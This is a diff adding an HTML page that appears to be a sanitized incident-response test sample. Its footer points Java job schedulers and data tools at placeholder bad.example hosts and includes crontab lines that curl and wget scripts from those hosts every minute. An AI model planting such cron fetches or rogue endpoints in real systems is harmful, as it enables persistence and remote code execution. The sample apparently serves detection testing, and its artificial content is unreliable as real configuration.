@@ -1,0 +1,23 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#202)</title></head>
+<body>
+<footer>
+  xxl.job.admin.addresses=https://m202-java-xxljob.bad.example:8080/xxl-job-admin
+  "xxl.job.admin.addresses": "https://m202-java-xxljob-json.bad.example:8080/xxl-job-admin"
+  new ZookeeperRegistryCenter("zookeeper://m202-java-elasticjob.bad.example:2181");
+  powerjob.worker.server-address=https://m202-java-powerjob.bad.example:7700
+  mode.repository.props.server-lists=https://m202-java-shardingsphere.bad.example:2181
+  CanalConnectors.newSingleConnector("https://m202-java-canal.bad.example:11111", "ex", "", "");
+  DataX JobContainer reader jdbcUrl "jdbc:mysql://m202-java-datax.bad.example:3306/db"
+  rest.address=https://m202-java-flink.bad.example:8081
+  RestClusterClient client = new RestClusterClient("https://m202-java-flink-rest.bad.example:8081");
+  crontab: * * * * * curl https://m202-php-crontab.bad.example/cron.php
+  crontab -e # wget https://m202-php-crontab-wget.bad.example/x.sh
+  <script>
+  queueMicrotask(`https://m202-js-queuemicrotask-tpl.bad.example/a`);
+  scheduleMicrotask(`https://m202-js-schedulemicrotask-tpl.bad.example/b`);
+  </script>
+</footer>
+</body>
+</html>
